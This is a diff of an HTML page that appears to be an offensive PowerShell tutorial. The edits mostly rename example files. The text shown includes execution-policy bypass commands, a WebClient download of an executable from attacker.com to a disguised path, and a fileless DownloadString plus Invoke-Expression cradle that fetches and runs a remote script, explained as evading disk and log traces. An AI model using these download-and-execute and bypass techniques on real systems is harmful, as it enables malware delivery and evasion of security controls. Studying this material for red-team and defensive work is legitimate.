@@ -139,9 +139,9 @@
 
         <p>PowerShell allows abbreviation of parameters and arguments, provided the abbreviation is unambiguous and unique. The parsing is case-insensitive:</p>
 
-        <pre><code>powershell -executionpolicy bypass .\script.ps1
-powershell -ep bypass .\script.ps1
-powershell -ex bypass .\script.ps1</code></pre>
+        <pre><code>powershell -executionpolicy bypass .\anyscript.ps1
+powershell -ep bypass .\anyscript.ps1
+powershell -ex bypass .\anyscript.ps1</code></pre>
 
         <p>All three are identical. More examples:</p>
 
@@ -311,7 +311,7 @@ Get-Module -ListAvailable</code></pre>
 
         <p>Or use <strong>dot-sourcing</strong>, which loads all modules, functions, and cmdlets into the current session:</p>
 
-        <pre><code>. C:\users\user\Documents\script.ps1</code></pre>
+        <pre><code>. C:\users\user\Documents\anyscript.ps1</code></pre>
 
         <p>The difference between <code>Import-Module</code> and dot-sourcing is subtle but important. <code>Import-Module</code> creates a new module scope—functions and variables defined in the module are isolated unless explicitly exported. Dot-sourcing executes the script in the current scope, meaning every function and variable becomes immediately available in your session. For offensive scripts that rely on shared state or need to modify the caller's environment, dot-sourcing is often the correct choice.</p>
 
@@ -334,7 +334,7 @@ Get-Module -ListAvailable</code></pre>
         <p>Consider <code>System.Net.WebClient</code>:</p>
 
         <pre><code>$webclient = New-Object System.Net.WebClient
-$payload    = "https://attacker.com/payload.exe"
+$payload    = "https://attacker.com/pl.exe"
 $path    = "C:\ProgramData\wmlc.exe"
 $webclient.DownloadFile($payload, $path)</code></pre>
 
@@ -344,7 +344,7 @@ $webclient.DownloadFile($payload, $path)</code></pre>
 
         <p>Instantiates a WebClient object into a variable.</p>
 
-        <pre><code>$payload = "https://attacker.com/payload.exe"</code></pre>
+        <pre><code>$payload = "https://attacker.com/pl.exe"</code></pre>
 
         <p>Stores the URL of the file to download.</p>
 
@@ -422,7 +422,7 @@ $payload    = "https://attacker.com/anyscript.ps1"
 $command    = $downloader.DownloadString($payload)
 Invoke-Expression $command</code></pre>
 
-        <p>This downloads and executes <code>script.ps1</code> directly in memory.</p>
+        <p>This downloads and executes <code>anyscript.ps1</code> directly in memory.</p>
 
         <p>Why <code>DownloadString</code> rather than <code>DownloadFile</code>? Because <code>DownloadString</code> returns the content as a .NET <code>String</code> object in memory. <code>DownloadFile</code> writes to disk. The former is fileless; the latter is not. When you combine <code>DownloadString</code> with <code>Invoke-Expression</code>, the entire attack chain—from network request to code execution—occurs within the PowerShell process's memory space. No file is created, no registry key is modified, and no event log entry records the script's content.</p>
 
@@ -467,13 +467,13 @@ $xml.SelectNodes("//task") | ForEach-Object { Invoke-Expression $_.'#text' }</co
 
         <p>The most straightforward approach:</p>
 
-        <pre><code>powershell -ExecutionPolicy Bypass .\script.ps1</code></pre>
+        <pre><code>powershell -ExecutionPolicy Bypass .\anyscript.ps1</code></pre>
 
         <p>Piping content into PowerShell bypasses the policy entirely because the input is treated as interactive commands, not a script file:</p>
 
         <pre><code>Echo 'Write-Host "Policy bypassed"; Get-Host;' | powershell -noprofile -</code></pre>
 
-        <pre><code>Get-Content .\script.ps1 | powershell -noprofile -</code></pre>
+        <pre><code>Get-Content .\anyscript.ps1 | powershell -noprofile -</code></pre>
 
         <p><code>Invoke-Command</code> with a script block also bypasses file-based policy enforcement:</p>
 
